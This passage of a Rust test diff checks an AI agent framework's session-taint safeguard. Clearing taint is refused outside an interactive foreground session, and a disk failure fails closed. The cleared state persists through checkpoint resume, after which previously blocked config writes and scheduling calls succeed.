+            .has_combined_external_and_personal_taint());
+        clear_agent
+            .checkpoint_manager
+            .as_ref()
+            .unwrap()
+            .save(&cp_before_clear)
+            .expect("save tainted cp");
+        clear_agent.current_checkpoint = Some(cp_before_clear);
+
+        // Non-interactive, subagent, background, and daemon `/taint clear` MUST all be refused!
+        let non_fg = clear_agent.handle_taint_slash("clear", false);
+        assert!(non_fg.contains("Refused") && clear_agent.effective_session_taint().is_tainted());
+
+        clear_agent.subagent_depth = 1;
+        let sub_refused = clear_agent.handle_taint_slash("clear", true);
+        assert!(
+            sub_refused.contains("Refused") && clear_agent.effective_session_taint().is_tainted()
+        );
+        assert!(clear_agent
+            .declassify_session_taint_by_interactive_user()
+            .is_err());
+        clear_agent.subagent_depth = 0;
+
+        clear_agent.supervised_background = true;
+        let bg_refused = clear_agent.handle_taint_slash("clear", true);
+        assert!(
+            bg_refused.contains("Refused") && clear_agent.effective_session_taint().is_tainted()
+        );
+        clear_agent.supervised_background = false;
+
+        clear_agent.config.execution_mode = crate::config::ExecutionMode::Daemon;
+        let daemon_refused = clear_agent.handle_taint_slash("clear", true);
+        assert!(
+            daemon_refused.contains("Refused")
+                && clear_agent.effective_session_taint().is_tainted()
+        );
+        clear_agent.config.execution_mode = crate::config::ExecutionMode::Yolo;
+
+        // Also test checkpoint-only taint (when `self.session_taint` was empty, taint sitting on
+        // `current_checkpoint` + `run_supervisor` must STILL be seen and cleared, and disk failure
+        // must fail closed without clearing memory!).
+        clear_agent.session_taint = crate::safety::taint_airlock::SessionTaintState::default();
+        assert!(
+            clear_agent.effective_session_taint().is_tainted(),
+            "effective_session_taint must detect taint on current_checkpoint / run_supervisor"
+        );
+
+        // Simulate disk persistence failure by pointing `checkpoint_manager` at a broken path
+        // where `<task_id>.json` is a directory instead of a regular file.
+        let broken_cp_dir = fake_home.path().join("broken_checkpoints");
+        let broken_mgr = CheckpointManager::new(broken_cp_dir.clone()).expect("broken mgr");
+        std::fs::create_dir_all(broken_cp_dir.join("taint-clear-roundtrip.json"))
+            .expect("poison checkpoint path with directory");
+        clear_agent.checkpoint_manager = Some(broken_mgr);
+        let failed_clear = clear_agent.handle_taint_slash("clear", true);
+        assert!(
+            failed_clear.contains("Failed to declassify"),
+            "disk failure must fail closed: {failed_clear}"
+        );
+        assert!(
+            clear_agent.effective_session_taint().is_tainted(),
+            "failed persistence must leave in-memory taint active so disk and memory never diverge"
+        );
+
+        // Restore valid `CheckpointManager` and execute foreground interactive `/taint clear`.
+        clear_agent.checkpoint_manager =
+            Some(CheckpointManager::new(checkpoints_dir.clone()).expect("valid mgr"));
+        let ok_clear = clear_agent.handle_taint_slash("clear", true);
+        assert!(
+            ok_clear.contains("Declassified session taint"),
+            "interactive foreground /taint clear should succeed: {ok_clear}"
+        );
+        assert!(!clear_agent.session_taint.is_tainted());
+        assert!(!clear_agent.effective_session_taint().is_tainted());
+        assert!(
+            !clear_agent
+                .run_supervisor
+                .run_session_taint(&sub_id)
+                .await
+                .unwrap()
+                .is_tainted(),
+            "RunSupervisor subagent taint must be cleared atomically"
+        );
+
+        // Save another checkpoint AFTER `/taint clear` — cleared taint MUST NOT resurrect!
+        let cp_after_clear =
+            clear_agent.to_checkpoint("taint-clear-roundtrip", "audit external doc");
+        assert!(!cp_after_clear.session_taint.is_tainted());
+        assert!(cp_after_clear.session_taint.provenance.is_empty());
+        clear_agent
+            .checkpoint_manager
+            .as_ref()
+            .unwrap()
+            .save(&cp_after_clear)
+            .expect("save post-clear checkpoint");
+
+        // Resume via `Agent::resume` and verify session stays CLEAN and previously blocked
+        // sinks (`selfware.toml` write) are now UNBLOCKED!
+        let mut resumed_clean = crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(Agent::resume(cfg.clone(), "taint-clear-roundtrip")),
+        )
+        .await
+        .expect("resume post-clear checkpoint");
+        assert!(!resumed_clean.session_taint.is_tainted());
+        assert!(!resumed_clean.effective_session_taint().is_tainted());
+        assert!(resumed_clean.session_taint.provenance.is_empty());
+
+        assert!(
+            check_taint_airlock(
+                &resumed_clean.effective_session_taint(),
+                "schedule_set",
+                r#"{"name":"daily","cron_expr":"0 9 * * *","task":"check"}"#,
+                &default_tool_metadata("schedule_set"),
+            )
+            .is_ok(),
+            "previously blocked schedule_set sink must be unblocked after /taint clear + resume"
+        );
+        crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(resumed_clean.execute_tool_batch(vec![(
+                "file_write".to_string(),
+                serde_json::json!({
+                    "path": selfware_toml.to_string_lossy(),
+                    "content": "model = \"clean-resumed\"\n"
+                })
+                .to_string(),
+                Some("call_unblocked_toml".to_string()),
+            )])),
+        )
+        .await
+        .expect("dispatch after declassified resume");
+        assert!(
+            selfware_toml.exists(),
+            "selfware.toml write must succeed once taint was cleared and resumed"
+        );
     }
 }
